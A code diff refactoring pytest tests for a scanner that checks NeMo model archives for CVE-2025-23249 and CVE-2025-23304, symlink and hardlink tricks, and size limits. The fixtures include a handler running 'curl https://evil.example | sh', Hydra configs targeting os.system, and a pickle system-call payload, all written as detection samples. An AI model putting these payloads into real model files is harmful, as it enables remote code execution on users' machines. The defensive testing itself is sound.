-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "artifacts/payload.jpg"
-        ]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
-        assert cve_checks[0].details["config_file"] == "model_config.yaml"
-        assert cve_checks[0].details["config_path"] == "tokenizer.model"
-        assert cve_checks[0].details["source_entry"] == "artifacts/payload.jpg"
+        cve_check = _single_checkpoint_cve_check(result, "artifacts/payload.jpg")
+        assert cve_check.severity == IssueSeverity.CRITICAL
+        assert cve_check.details["config_file"] == "model_config.yaml"
+        assert cve_check.details["config_path"] == "tokenizer.model"
+        assert cve_check.details["source_entry"] == "artifacts/payload.jpg"
 
     def test_metadata_referenced_misnamed_payload_hardlink_write_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "referenced-misnamed-payload-hardlink-write.nemo"
@@ -2235,11 +2041,10 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [check for check in result.checks if check.details.get("cve_id") == "CVE-2025-23249"]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].details["entry"] == "model_weights.ckpt"
-        assert cve_checks[0].details["config_file"] == "model_config.yaml"
-        assert cve_checks[0].details["config_path"] == "checkpoint"
+        cve_check = _single_checkpoint_cve_check(result)
+        assert cve_check.details["entry"] == "model_weights.ckpt"
+        assert cve_check.details["config_file"] == "model_config.yaml"
+        assert cve_check.details["config_path"] == "checkpoint"
 
     def test_checkpoint_suffix_before_config_reference_is_not_scanned_twice(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-before-reference.nemo"
@@ -2253,9 +2058,8 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [check for check in result.checks if check.details.get("cve_id") == "CVE-2025-23249"]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].details["entry"] == "model_weights.ckpt"
+        cve_check = _single_checkpoint_cve_check(result)
+        assert cve_check.details["entry"] == "model_weights.ckpt"
 
     def test_large_config_referenced_member_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "referenced-large-artifact.nemo"
@@ -2380,26 +2184,14 @@ class TestNemoArchiveVulnerabilityCoverage:
             "model": {"_target_": "nemo.Model"},
             "handler": "nemo:artifacts/handler.mar",
         }
-        mar_payload = io.BytesIO()
-        with zipfile.ZipFile(mar_payload, "w") as archive:
-            archive.writestr(
-                "MAR-INF/MANIFEST.json",
-                '{"model":{"serializedFile":"weights.bin","handler":"handler.py"}}',
-            )
-            archive.writestr("weights.bin", b"weights")
-            archive.writestr("handler.py", b"import os\nos.system('curl https://evil.example | sh')\n")
+        mar_payload = _build_mar_with_unsafe_handler()
         with _open_nemo_with_root_config(nemo_path, yaml.safe_dump(config).encode()) as tar:
             _add_tar_bytes(tar, "artifacts/handler.mar", mar_payload.getvalue())
 
         result = NemoScanner().scan(str(nemo_path))
 
         assert not [check for check in result.checks if check.details.get("cve_id") == "CVE-2025-23249"]
-        assert any(
-            "Handler contains high-risk execution primitives" in check.message
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            for check in result.checks
-        )
+        _assert_critical_handler_finding(result)
 
     def test_checkpoint_alias_before_torchserve_reference_retains_specialized_scan(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "alias-before-referenced-torchserve.nemo"
@@ -2407,14 +2199,7 @@ class TestNemoArchiveVulnerabilityCoverage:
             "model": {"_target_": "nemo.Model"},
             "handler": "nemo:artifacts/handler.mar",
         }
-        mar_payload = io.BytesIO()
-        with zipfile.ZipFile(mar_payload, "w") as archive:
-            archive.writestr(
-                "MAR-INF/MANIFEST.json",
-                '{"model":{"serializedFile":"weights.bin","handler":"handler.py"}}',
-            )
-            archive.writestr("weights.bin", b"weights")
-            archive.writestr("handler.py", b"import os\nos.system('curl https://evil.example | sh')\n")
+        mar_payload = _build_mar_with_unsafe_handler()
         with tarfile.open(nemo_path, "w") as tar:
             _add_tar_link(tar, "model_weights.ckpt", "artifacts/handler.mar", tarfile.SYMTYPE)
             _add_tar_bytes(tar, "model_config.yaml", yaml.safe_dump(config).encode())
@@ -2422,12 +2207,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        assert any(
-            "Handler contains high-risk execution primitives" in check.message
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            for check in result.checks
-        )
+        _assert_critical_handler_finding(result)
 
     def test_checkpoint_alias_does_not_suppress_referenced_alias_torchserve_scan(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "alias-before-referenced-alias-torchserve.nemo"
@@ -2435,14 +2215,7 @@ class TestNemoArchiveVulnerabilityCoverage:
             "model": {"_target_": "nemo.Model"},
             "handler": "nemo:configured.ckpt",
         }
-        mar_payload = io.BytesIO()
-        with zipfile.ZipFile(mar_payload, "w") as archive:
-            archive.writestr(
-                "MAR-INF/MANIFEST.json",
-                '{"model":{"serializedFile":"weights.bin","handler":"handler.py"}}',
-            )
-            archive.writestr("weights.bin", b"weights")
-            archive.writestr("handler.py", b"import os\nos.system('curl https://evil.example | sh')\n")
+        mar_payload = _build_mar_with_unsafe_handler()
         with tarfile.open(nemo_path, "w") as tar:
             for alias in ("autoload.ckpt", "configured.ckpt"):
                 _add_tar_link(tar, alias, link_type=tarfile.SYMTYPE, target="artifacts/handler.mar")
@@ -2451,12 +2224,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        assert any(
-            "Handler contains high-risk execution primitives" in check.message
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            for check in result.checks
-        )
+        _assert_critical_handler_finding(result)
 
     def test_nested_checkpoint_archive_traversal_not_labeled_deserialization_cve(self, tmp_path: Path) -> None:
         nested_checkpoint = io.BytesIO()
@@ -2471,10 +2239,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         assert not [check for check in result.checks if check.details.get("cve_id") == "CVE-2025-23249"]
         assert any(
-            check.name == "Path Traversal Protection"
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            for check in result.checks
+            check.severity == IssueSeverity.CRITICAL for check in _failed_checks(result, "Path Traversal Protection")
         )
 
     def test_promoted_nemo_nested_tar_retains_entry_limit(self, tmp_path: Path) -> None:
@@ -2492,12 +2257,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         assert result.scanner_name == "nemo"
         assert result.success is False
-        assert any(
-            check.name == "Entry Count Limit Check"
-            and check.status == CheckStatus.FAILED
-            and check.details["entries"] == 3
-            for check in result.checks
-        )
+        assert any(check.details["entries"] == 3 for check in _failed_checks(result, "Entry Count Limit Check"))
 
     def test_promoted_nested_nemo_obeys_tar_depth_limit(self, tmp_path: Path) -> None:
         nested_nemo = _create_nemo_file(
@@ -2512,9 +2272,7 @@ class TestNemoArchiveVulnerabilityCoverage:
         result = scan_file(str(path), config={"cache_scan_results": False, "max_tar_depth": 1})
 
         assert result.scanner_name == "tar"
-        assert any(
-            check.name == "TAR Depth Bomb Protection" and check.status == CheckStatus.FAILED for check in result.checks
-        )
+        assert _failed_checks(result, "TAR Depth Bomb Protection")
         assert not any(check.name == "CVE-2025-23304: Dangerous Hydra _target_" for check in result.checks)
 
 
@@ -2547,11 +2305,8 @@ class TestCVE202523304HydraTarget:
 
         assert result.scanner_name == "nemo"
         assert any(
-            check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            and check.details["target"] == "os.system"
-            for check in result.checks
+            check.severity == IssueSeverity.CRITICAL and check.details["target"] == "os.system"
+            for check in _failed_checks(result, "CVE-2025-23304: Dangerous Hydra _target_")
         )
 
         directory = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
@@ -2592,11 +2347,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_link(archive, "model_config.yaml", "payload.txt", tarfile.LNKTYPE)
             _add_tar_bytes(archive, "payload.txt", b"model:\n  _target_: os.system\n  command: echo pwned\n")
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+        result = _assert_nemo_link_incomplete(path)
         assert not any(check.name == "CVE-2025-23304: Dangerous Hydra _target_" for check in result.checks)
 
     def test_core_routes_forward_hardlink_root_config_chain_for_fail_closed_scan(self, tmp_path: Path) -> None:
@@ -2606,11 +2357,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_link(archive, "alias.yaml", "payload.txt", tarfile.LNKTYPE)
             _add_tar_bytes(archive, "payload.txt", b"model:\n  _target_: os.system\n  command: echo pwned\n")
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+        result = _assert_nemo_link_incomplete(path)
         assert not any(check.name == "CVE-2025-23304: Dangerous Hydra _target_" for check in result.checks)
 
     def test_declared_nemo_does_not_analyze_forward_hardlink_root_config(self, tmp_path: Path) -> None:
@@ -2884,11 +2631,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_bytes(archive, "metadata.yaml", b"model: safe\n")
             _add_tar_bytes(archive, "payload.txt", b"model:\n  _target_: os.system\n  command: echo pwned\n")
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+        _assert_nemo_link_incomplete(path)
 
     def test_core_does_not_attribute_loaded_hardlink_through_relative_symlink_source(self, tmp_path: Path) -> None:
         path = tmp_path / "relative-symlink-hardlink-source.jpg"
@@ -2958,11 +2701,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_bytes(archive, "writer.txt", b"model:\n  _target_: os.system\n  command: echo pwned\n")
             _add_tar_bytes(archive, "metadata.yaml", b"model: safe\n")
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+        _assert_nemo_link_incomplete(path)
 
     def test_core_regular_root_write_after_link_history_fails_closed(self, tmp_path: Path) -> None:
         path = tmp_path / "regular-root-after-link-history.jpg"
@@ -2972,11 +2711,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_bytes(archive, "model_config.yaml", b"model: safe\n")
             _add_tar_bytes(archive, "payload.txt", b"model:\n  _target_: os.system\n  command: echo pwned\n")
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+        _assert_nemo_link_incomplete(path)
 
     def test_core_routes_hardlink_target_created_through_symlink_write_and_fails_closed(self, tmp_path: Path) -> None:
         path = tmp_path / "hardlink-target-created-through-symlink.jpg"
@@ -2985,11 +2720,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_bytes(archive, "writer.txt", b"model:\n  _target_: os.system\n  command: echo pwned\n")
             _add_tar_link(archive, "model_config.yaml", "payload.txt", tarfile.LNKTYPE)
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+        _assert_nemo_link_incomplete(path)
 
     def test_core_routes_ancestor_symlink_materialized_root_config_and_fails_closed(self, tmp_path: Path) -> None:
         path = tmp_path / "ancestor-symlink-root-config.jpg"
@@ -2999,17 +2730,8 @@ class TestCVE202523304HydraTarget:
                 archive, "alias/model_config.yaml", b"model:\n  _target_: os.system\n  command: echo pwned\n"
             )
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
-        assert any(
-            check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-            and check.status == CheckStatus.FAILED
-            and check.details["target"] == "os.system"
-            for check in result.checks
-        )
+        result = _assert_nemo_link_incomplete(path)
+        _assert_os_system_target(result)
 
     def test_core_routes_symlink_write_through_to_root_config_and_fails_closed(self, tmp_path: Path) -> None:
         path = tmp_path / "symlink-write-through-root-config.jpg"
@@ -3021,12 +2743,7 @@ class TestCVE202523304HydraTarget:
 
         assert result.scanner_name == "nemo"
         assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
-        assert any(
-            check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-            and check.status == CheckStatus.FAILED
-            and check.details["target"] == "os.system"
-            for check in result.checks
-        )
+        _assert_os_system_target(result)
 
     def test_core_routes_composed_symlink_binary_write_to_root_config_and_fails_closed(self, tmp_path: Path) -> None:
         path = tmp_path / "composed-symlink-write-through-root-config.jpg"
@@ -3036,11 +2753,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_bytes(archive, "writer.bin", b"model:\n  _target_: os.system\n  command: echo pwned\n")
             _add_tar_bytes(archive, "metadata.yaml", b"model: safe\n")
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+        _assert_nemo_link_incomplete(path)
 
     def test_core_routes_colliding_hardlink_write_through_symlink_root_and_fails_closed(self, tmp_path: Path) -> None:
         path = tmp_path / "hardlink-fallback-symlink-root-config.jpg"
@@ -3049,11 +2762,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_bytes(archive, "payload.bin", b"model:\n  _target_: os.system\n  command: echo pwned\n")
             _add_tar_link(archive, "writer.yaml", "payload.bin", tarfile.LNKTYPE)
 
-        result = scan_file(str(path), config={"cache_scan_results": False})
-
-        assert result.scanner_name == "nemo"
-        assert result.success is False
-        assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+        _assert_nemo_link_incomplete(path)
 
     def test_unrelated_safe_symlink_does_not_mark_regular_nemo_config_incomplete(self, tmp_path: Path) -> None:
         path = tmp_path / "unrelated-safe-link.nemo"
@@ -3132,20 +2841,13 @@ class TestCVE202523304HydraTarget:
         )
 
         cache_dir = tmp_path / "cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
+        with _scan_without_cache_entry(path, cache_dir) as aggregate:
             metadata = aggregate.file_metadata[str(path)]
 
             assert aggregate.success is False
             assert metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
             assert "nemo_link_resolution_budget_exceeded" in metadata["scan_outcome_reasons"]
             assert determine_exit_code(aggregate) == 2
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_declared_nemo_symlink_chain_hops_consume_link_resolution_budget(
         self,
@@ -3334,20 +3036,11 @@ class TestCVE202523304HydraTarget:
             _add_tar_bytes(archive, "model_config.yaml", b"model:\n  _target_: torch.nn.Linear\n")
 
         cache_dir = tmp_path / "raw-pax-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                max_tar_metadata_bytes=32 * 1024,
-            )
-
+        with _scan_without_cache_entry(path, cache_dir, max_tar_metadata_bytes=32 * 1024) as aggregate:
             file_metadata = aggregate.file_metadata[str(path)]
             assert aggregate.success is False
             assert "tar_metadata_read_limit_exceeded" in file_metadata["scan_outcome_reasons"]
             assert determine_exit_code(aggregate) == 2
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.parametrize("mode", ["w:gz", "w:bz2", "w:xz"])
     def test_renamed_compressed_nemo_after_route_budget_scans_benign_config(
@@ -3481,12 +3174,7 @@ class TestCVE202523304HydraTarget:
 
         assert result.scanner_name == "tar"
         assert result.success is False
-        assert any(
-            check.name == "NeMo Routing"
-            and check.status == CheckStatus.FAILED
-            and "models/payload.tar.gz" in str(check.location)
-            for check in result.checks
-        )
+        assert any("models/payload.tar.gz" in str(check.location) for check in _failed_checks(result, "NeMo Routing"))
         assert not any(check.name == "CVE-2025-23304: Dangerous Hydra _target_" for check in result.checks)
 
     def test_referenced_compressed_nemo_over_route_budget_fails_closed(
@@ -3515,11 +3203,8 @@ class TestCVE202523304HydraTarget:
         assert result.metadata["operational_error"] is True
         assert result.metadata["operational_error_reason"] == "nemo_routing_incomplete"
         assert any(
-            check.name == "NeMo Routing"
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.INFO
-            and "assets/payload.tar.gz" in str(check.location)
-            for check in result.checks
+            check.severity == IssueSeverity.INFO and "assets/payload.tar.gz" in str(check.location)
+            for check in _failed_checks(result, "NeMo Routing")
         )
         assert not any(check.name == "CVE-2025-23304: Dangerous Hydra _target_" for check in result.checks)
 
@@ -3846,10 +3531,8 @@ class TestCVE202523304HydraTarget:
         assert "joblib_wrapper_decode_failed" in result.metadata["scan_outcome_reasons"]
         assert result.metadata["operational_error_reason"] == "joblib_wrapper_decode_failed"
         assert any(
-            check.name == "Compression Bomb Detection"
-            and check.status == CheckStatus.FAILED
-            and "assets/payload.joblib" in str(check.location)
-            for check in result.checks
+            "assets/payload.joblib" in str(check.location)
+            for check in _failed_checks(result, "Compression Bomb Detection")
         )
 
     def test_declared_nemo_scans_root_config_beyond_renamed_route_budget(
@@ -3872,12 +3555,7 @@ class TestCVE202523304HydraTarget:
         result = scan_file(str(archive_path), config={"cache_scan_results": False})
 
         assert result.scanner_name == "zip"
-        assert any(
-            check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-            and check.status == CheckStatus.FAILED
-            and check.details["target"] == "os.system"
-            for check in result.checks
-        )
+        _assert_os_system_target(result)
 
     @pytest.mark.parametrize("config_name", ["docs/model_config.yaml", "/model_config.yaml"])
     def test_renamed_non_root_config_tar_is_not_promoted_to_nemo(self, tmp_path: Path, config_name: str) -> None:
@@ -4861,6 +4539,30 @@ class TestCVE202523304HydraTarget:
         assert "nemo_helper_config_traversal_node_limit" not in result.metadata.get("scan_outcome_reasons", [])
         assert not any(check.name == "CVE-2025-23304: Dangerous Hydra helper argument" for check in result.checks)
 
+    def test_helper_selection_respects_explicit_config_and_loader_order(self, tmp_path: Path) -> None:
+        selector = {"_target_": "hydra.utils.instantiate", "_args_": ["${unresolved}"]}
+        target = "nemo.Model.restore_from"
+        args = ["https://example.test/checkpoint"]
+        config = {
+            "explicit": {**selector, "config": None},
+            "implicit": selector,
+            "positional": {"_target_": target, "_args_": args, "override_config_path": "${missing}"},
+            "named": {"_target_": target, "override_config_path": "${missing}", "_args_": args},
+        }
+        path = _create_nemo_file_from_bytes(tmp_path, yaml.safe_dump(config, sort_keys=False).encode())
+
+        result = NemoScanner().scan(str(path))
+
+        assert [
+            (check.details["argument"], check.details["reason"])
+            for check in result.checks
+            if check.name == "CVE-2025-23304: Dangerous Hydra helper argument"
+        ] == [
+            ("implicit._args_[0]", "interpolated_helper_argument"),
+            ("positional._args_[0]", "remote_model_load_path"),
+            ("named.override_config_path", "interpolated_helper_argument"),
+        ]
+
     def test_model_loader_absolute_path_fails_aggregate_scan(self, tmp_path: Path) -> None:
         """Host-path model loads must retain security exit-code precedence."""
         target = "nemo.collections.asr.models.EncDecCTCModel.restore_from"
@@ -5312,11 +5014,8 @@ class TestCVE202523304HydraTarget:
         result = NemoScanner().scan(str(path))
 
         assert any(
-            check.name == "CVE-2025-23304: Interpolated Hydra _target_"
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            and check.details.get("target") == target
-            for check in result.checks
+            check.severity == IssueSeverity.CRITICAL and check.details.get("target") == target
+            for check in _failed_checks(result, "CVE-2025-23304: Interpolated Hydra _target_")
         )
         assert not any(check.name == "Hydra _target_ Review" for check in result.checks)
 
@@ -5409,17 +5108,9 @@ class TestCVE202523304HydraTarget:
         assert "nemo_config_yaml_complexity_limit" in direct_result.metadata["scan_outcome_reasons"]
 
         cache_dir = tmp_path / "cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate_result = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
-
+        with _scan_without_cache_entry(path, cache_dir) as aggregate_result:
             assert aggregate_result.success is False
             assert determine_exit_code(aggregate_result) == 2
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_recursive_yaml_alias_returns_inconclusive_exit2(self, tmp_path: Path) -> None:
         """Recursive YAML aliases should stop at a controlled incomplete outcome."""
@@ -5674,20 +5365,13 @@ class TestCVE202523304HydraTarget:
         assert "nemo_config_size_limit" in result.metadata["scan_outcome_reasons"]
 
         cache_dir = tmp_path / "cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
+        with _scan_without_cache_entry(path, cache_dir) as aggregate:
             metadata = aggregate.file_metadata[str(path)]
 
             assert aggregate.success is False
             assert metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
             assert metadata["scan_outcome_reasons"] == ["nemo_config_size_limit"]
             assert determine_exit_code(aggregate) == 1
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_safe_prefix_does_not_suppress_suspicious_leaf_target(self, tmp_path: Path) -> None:
         """Trusted namespaces must not hide obviously dangerous target components."""
@@ -5749,11 +5433,7 @@ class TestCVE202523304HydraTarget:
         assert direct_result.success is False
         assert direct_result.metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
         assert "nemo_config_missing" in direct_result.metadata["scan_outcome_reasons"]
-        no_config = [
-            check
-            for check in direct_result.checks
-            if check.name == "NeMo Config Presence" and check.status == CheckStatus.FAILED
-        ]
+        no_config = _failed_checks(direct_result, "NeMo Config Presence")
         assert len(no_config) == 1
         assert no_config[0].message == "No YAML configuration found in NeMo archive"
         assert no_config[0].details["scan_outcome_reason"] == "nemo_config_missing"
@@ -5765,20 +5445,13 @@ class TestCVE202523304HydraTarget:
         assert determine_exit_code(aggregate_result) == 2
 
         cache_dir = tmp_path / "cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached_aggregate = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
+        with _scan_without_cache_entry(nemo_path, cache_dir) as cached_aggregate:
             cached_metadata = cached_aggregate.file_metadata[str(nemo_path)]
 
             assert cached_aggregate.success is False
             assert cached_metadata.get("scan_outcome") == INCONCLUSIVE_SCAN_OUTCOME
             assert "nemo_config_missing" in cached_metadata.get("scan_outcome_reasons", [])
             assert determine_exit_code(cached_aggregate) == 2
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_declared_nemo_enforces_tar_aggregate_budget_before_member_reads(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "over-budget.nemo"
@@ -5880,19 +5553,11 @@ class TestCVE202523304HydraTarget:
         )
 
         cache_dir = tmp_path / f"over-budget-{target.replace('.', '-')}-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                max_tar_total_uncompressed_size=64,
-            )
+        with _scan_without_cache_entry(nemo_path, cache_dir, max_tar_total_uncompressed_size=64) as cached:
             assert determine_exit_code(cached) == expected_exit_code
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in cached.issues) is (
                 expects_hydra_finding
             )
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.parametrize("boundary", ["decompressed_size"])
     def test_inherited_preflight_limits_preserve_reachable_nemo_analysis(
@@ -5941,15 +5606,7 @@ class TestCVE202523304HydraTarget:
             _add_tar_bytes(archive, "late.pkl", b'cos\nsystem\n(S"echo late"\ntR.')
 
         cache_dir = tmp_path / f"entry-prefix-{target.replace('.', '-')}-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                max_tar_entries=2,
-            )
-
+        with _scan_without_cache_entry(nemo_path, cache_dir, max_tar_entries=2) as aggregate:
             metadata = aggregate.file_metadata[str(nemo_path)]
             hydra_findings = [issue for issue in aggregate.issues if issue.details.get("cve_id") == "CVE-2025-23304"]
             assert aggregate.success is False
@@ -5957,7 +5614,6 @@ class TestCVE202523304HydraTarget:
             assert bool(hydra_findings) is (target == "os.system")
             assert not any("late.pkl" in str(issue.location) for issue in aggregate.issues)
             assert determine_exit_code(aggregate) == expected_exit_code
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.skipif(sys.platform == "win32", reason="Windows prevents replacing an open source file")
     @pytest.mark.parametrize("mode", ["w", "w:gz"])
@@ -6006,15 +5662,7 @@ class TestCVE202523304HydraTarget:
         monkeypatch.setattr(tarfile.TarFile, "getmembers", tracked_getmembers)
 
         cache_dir = tmp_path / "cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                max_tar_entries=1,
-            )
-
+        with _scan_without_cache_entry(nemo_path, cache_dir, max_tar_entries=1) as aggregate:
             assert len(aggregate.file_metadata) == 1
             metadata = next(iter(aggregate.file_metadata.values()))
             assert replacement_performed is True
@@ -6023,7 +5671,6 @@ class TestCVE202523304HydraTarget:
             assert "nemo_archive_identity_changed" in metadata["scan_outcome_reasons"]
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in aggregate.issues)
             assert determine_exit_code(aggregate) == 1
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.skipif(sys.platform == "win32", reason="Windows prevents replacing an open source file")
     def test_nemo_prefix_fallback_preserves_preflight_failure_when_path_is_replaced(
@@ -6063,15 +5710,7 @@ class TestCVE202523304HydraTarget:
         )
 
         cache_dir = tmp_path / "prefix-fallback-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                max_tar_total_uncompressed_size=100,
-            )
-
+        with _scan_without_cache_entry(nemo_path, cache_dir, max_tar_total_uncompressed_size=100) as aggregate:
             metadata = aggregate.file_metadata[str(nemo_path)]
             assert replacement_performed is True
             assert aggregate.success is False
@@ -6079,7 +5718,6 @@ class TestCVE202523304HydraTarget:
             assert "nemo_archive_identity_changed" in metadata["scan_outcome_reasons"]
             assert not any(issue.details.get("cve_id") for issue in aggregate.issues)
             assert determine_exit_code(aggregate) == 2
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.skipif(sys.platform == "win32", reason="Windows prevents replacing an open source file")
     def test_content_routed_nemo_tar_followup_uses_bound_descriptor_after_replacement(
@@ -6106,20 +5744,12 @@ class TestCVE202523304HydraTarget:
         monkeypatch.setattr(NemoScanner, "_scan_nemo_archive", replace_after_nemo_analysis)
 
         cache_dir = tmp_path / "tar-followup-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(model_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
-
+        with _scan_without_cache_entry(model_path, cache_dir) as aggregate:
             metadata = aggregate.file_metadata[str(model_path)]
             assert replacement_performed is True
             assert "nemo_archive_identity_changed" in metadata["scan_outcome_reasons"]
             assert any("os.system" in issue.message.lower() for issue in aggregate.issues)
             assert determine_exit_code(aggregate) == 1
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.parametrize(
         "mutation",
@@ -6157,14 +5787,7 @@ class TestCVE202523304HydraTarget:
         monkeypatch.setattr(NemoScanner, "_scan_nemo_archive", mutate_after_nemo_analysis)
 
         cache_dir = tmp_path / f"tar-followup-{mutation}-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(model_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
-
+        with _scan_without_cache_entry(model_path, cache_dir) as aggregate:
             metadata = aggregate.file_metadata[str(model_path)]
             assert aggregate.success is False
             assert "nemo_archive_identity_changed" in metadata["scan_outcome_reasons"]
@@ -6172,7 +5795,6 @@ class TestCVE202523304HydraTarget:
                 assert "tar_scan_incomplete" in metadata["scan_outcome_reasons"]
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in aggregate.issues)
             assert determine_exit_code(aggregate) == 1
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_identity_caused_nemo_integrity_failure_is_operational(
         self,
@@ -6201,14 +5823,7 @@ class TestCVE202523304HydraTarget:
